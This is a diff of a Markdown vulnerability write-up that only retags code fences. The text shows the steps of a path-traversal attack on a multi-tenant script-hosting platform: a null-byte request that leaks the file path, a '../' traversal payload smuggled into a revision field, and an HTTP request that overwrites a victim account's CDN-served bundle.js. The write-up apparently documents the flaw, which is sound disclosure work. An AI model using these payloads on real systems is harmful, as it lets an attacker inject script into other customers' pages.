@@ -34,7 +34,7 @@ Send malformed request forcing absolute-path error. Null byte
 
 Reveals path template:
 
-```
+```text
 /data/<platform>/accounts/<your-account>/templates/<profile>/<revision>/bundle.js
 ```
 
@@ -42,7 +42,7 @@ Reveals path template:
 
 Same template with victim account ID:
 
-```
+```text
 /data/<platform>/accounts/<victim-account>/templates/<profile>/<revision>/bundle.js
 ```
 
@@ -51,7 +51,7 @@ Account ID often discoverable from public CDN URLs
 
 ### Step 3 — Craft traversal payload
 
-```
+```text
 revision=<legitimate-revision>/../../../../<victim-account>/templates/main
 ```
 
@@ -74,7 +74,7 @@ Content-Type: application/x-www-form-urlencoded
 account=attacker-account&profile=main%00&type=profile&template=profile.loader&code=// probe
 ```
 
-```
+```text
 Error writing file: /data/platform/accounts/attacker-account/templates/main/current/bundle.js
 ```
 
@@ -92,13 +92,13 @@ account=attacker-account&profile=main&type=revision&template=revision.loader
 
 HTTP 200 → platform writes to:
 
-```
+```text
 /data/platform/accounts/victim-account/templates/main/current/bundle.js
 ```
 
 Served at:
 
-```
+```text
 https://cdn.target.example.com/scripts/victim-account/main/prod/bundle.js
 ```
 
